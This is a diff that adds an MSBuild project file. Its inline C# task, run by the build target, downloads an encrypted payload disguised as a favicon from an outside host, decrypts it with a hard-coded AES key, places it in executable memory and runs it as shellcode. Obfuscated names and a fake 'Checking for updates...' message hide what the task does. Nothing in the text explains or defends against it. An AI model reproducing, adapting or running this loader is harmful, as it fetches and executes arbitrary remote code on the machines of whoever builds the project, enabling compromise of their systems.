@@ -1,0 +1,104 @@
+
+<Project xmlns="http://schemas.microsoft.com/developer/msbuild/2003" ToolsVersion="4.0">
+    <ItemGroup>
+      <Reference Include="System" />
+      <Reference Include="System.Core" />
+      <Reference Include="System.Xml.Linq" />
+      <Reference Include="System.Data.DataSetExtensions" />
+      <Reference Include="Microsoft.CSharp" />
+      <Reference Include="System.Data" />
+      <Reference Include="System.Net" />
+      <Reference Include="System.Xml" />
+    </ItemGroup>
+ <Target Name="Hello">
+    <ClassExample/>
+ </Target>
+ 
+ <UsingTask TaskName="ClassExample" TaskFactory="CodeTaskFactory" AssemblyFile="C:\Windows\Microsoft.Net\Framework\v4.0.30319\Microsoft.Build.Tasks.v4.0.dll">
+ <Task>
+    <Using Namespace="System"/>                                                                                                                                                                                                            
+    <Using Namespace="System.Reflection"/>                                                                                                                                                                                                 
+    <Using Namespace="System.Diagnostics"/> 
+    <Using Namespace="System.Net"/>                                                                                                                                                                                               
+    <Code Type="Class" Language="cs">                                                                                                                                                                                                      
+    <![CDATA[                                                                                                                                                                                                                              
+        using System;                                                                                                                                                                                                                      
+        using System.IO;  
+        using System.Text;                                                                                                                                                                                                                 
+        using System.Reflection;                                                                                                                                                                                                           
+        using Microsoft.CSharp;                                                                                                                                                                                                            
+        using System.Runtime.InteropServices;                                                                                                                                                                                              
+        using Microsoft.Build.Framework;                                                                                                                                                                                                   
+        using Microsoft.Build.Utilities;       
+        using System.Security.Cryptography;     
+        using System.Net; 
+        delegate UInt32 dl();
+                                                                                                                                                                                      
+        public class ClassExample : Task, ITask                                                                                                                                                                                            
+        {                                                                                                                                                                                                                                  
+            public override bool Execute()
+            {
+                ServicePointManager.SecurityProtocol = (SecurityProtocolType)3072;
+                IntPtr handle=GetConsoleWindow();
+                WebClient we = new WebClient();
+                      IWebProxy defaultProxy = WebRequest.DefaultWebProxy;
+                      if (defaultProxy != null){
+                          defaultProxy.Credentials = CredentialCache.DefaultCredentials;
+                          we.Proxy = defaultProxy;
+                      }
+                      byte[] cpguechre = we.DownloadData("https://news.berylia.org/fav.ico");
+                Console.Write("Checking for updates...");
+                byte[] ucreocre = MoveSchool(cpguechre);
+                
+               
+                IntPtr funcAddr = VirtualAlloc(IntPtr.Zero, (UInt32)ucreocre.Length, MEM_COMMIT, PAGE_EXECUTE_READWRITE);
+                Sleep(1181);
+                Console.WriteLine("Done");
+                Marshal.Copy(ucreocre , 0, (IntPtr)(funcAddr), ucreocre.Length);
+                dl hf = (dl)Marshal.GetDelegateForFunctionPointer(funcAddr, typeof(dl));
+                
+                hf();
+                return true;
+            }
+            static byte[] MoveSchool(byte[] lecture){
+            byte[] Key = { 0x5d,0xde,0xd3,0xeb,0xa0,0x2e,0x25,0x8d,0x21,0x84,0x39,0xe8,0x94,0x84,0x13,0xa8 };
+            byte[] IV = { 0x2e,0xed,0x3a,0x86,0x17,0x58,0x1d,0x09,0x23,0xd9,0x2d,0x72,0x7f,0x75,0x97,0x17 };
+            byte[] aes_out = null;
+            using (Aes aesAlg = Aes.Create())
+            {
+                aesAlg.Key = Key;
+                aesAlg.IV = IV;
+
+                ICryptoTransform ryptor = aesAlg.CreateDecryptor(aesAlg.Key, aesAlg.IV);
+                using (MemoryStream msDecrypt = new MemoryStream(lecture))
+                {
+                    using (CryptoStream csDecrypt = new CryptoStream(msDecrypt, ryptor, CryptoStreamMode.Read))
+                    {
+                        using (MemoryStream clearData = new MemoryStream())
+                        {
+                            csDecrypt.CopyTo(clearData);
+                            return clearData.ToArray();
+                        }
+                    }
+                }
+            }
+            }
+            private static UInt32 MEM_COMMIT = 0x1000;
+            private static UInt32 PAGE_EXECUTE_READWRITE = 0x40;
+        
+            [DllImport("kernel32")]
+            private static extern IntPtr VirtualAlloc(IntPtr lpStartAddr, UInt32 size, UInt32 flAllocationType, UInt32 flProtect);
+            [DllImport("kernel32.dll")]
+            private static extern void Sleep(UInt32 dwMilliseconds);
+                [DllImport("User32")]
+            private static extern int ShowWindow(IntPtr hwnd, int nCmdShow);
+            [DllImport("user32.dll")]
+            static extern IntPtr GetActiveWindow();
+            [DllImport("kernel32.dll")]
+            static extern IntPtr GetConsoleWindow();
+        }
+        ]]>
+        </Code>
+    </Task>
+    </UsingTask>
+</Project>
